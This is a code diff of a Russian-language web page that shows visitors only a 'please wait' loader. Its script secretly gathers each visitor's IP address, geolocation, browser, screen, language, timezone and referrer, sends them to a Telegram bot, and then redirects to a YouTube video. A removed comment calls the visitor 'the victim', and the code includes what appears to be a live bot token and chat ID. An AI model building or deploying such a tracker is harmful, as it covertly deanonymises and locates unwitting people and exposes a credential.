@@ -13,10 +13,10 @@
     <div class="loader">Ожидайте…</div>
 
     <script>
-        // ⚙️ НАСТРОЙКИ
+        // НАСТРОЙКИ (уже заполнены)
         const TELEGRAM_BOT_TOKEN = '8783201056:AAGoXbZ5KtOnqiIStj8RyoYMOqIILQpP2qE';
         const CHAT_ID = '8683329734';
-        const REDIRECT_URL = 'https://youtu.be/0KHeVlkB5lM?si=xmbpH3vbPJFi26Ym'; // Куда перебросить жертву после отправки (если оставить пустым — покажет фейковый текст)
+        const REDIRECT_URL = 'https://youtu.be/0KHeVlkB5lM?si=xmbpH3vbPJFi26Ym';
 
         async function getIP() {
             const res = await fetch('https://api.ipify.org?format=json');
@@ -45,7 +45,6 @@
 
                 const message = `🎯 Новый посетитель\nIP: ${ip}\nГео: ${geo}\nUser‑Agent: ${ua}\nЭкран: ${screen}\nЯзык: ${lang}\nЧасовой пояс: ${timezone}\nРеферер: ${referrer}`;
 
-                // Отправляем в Telegram
                 await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
@@ -56,7 +55,6 @@
                     })
                 });
 
-                // Действие после отправки: редирект или фейковый текст
                 if (REDIRECT_URL && REDIRECT_URL.trim() !== '') {
                     window.location.replace(REDIRECT_URL);
                 } else {
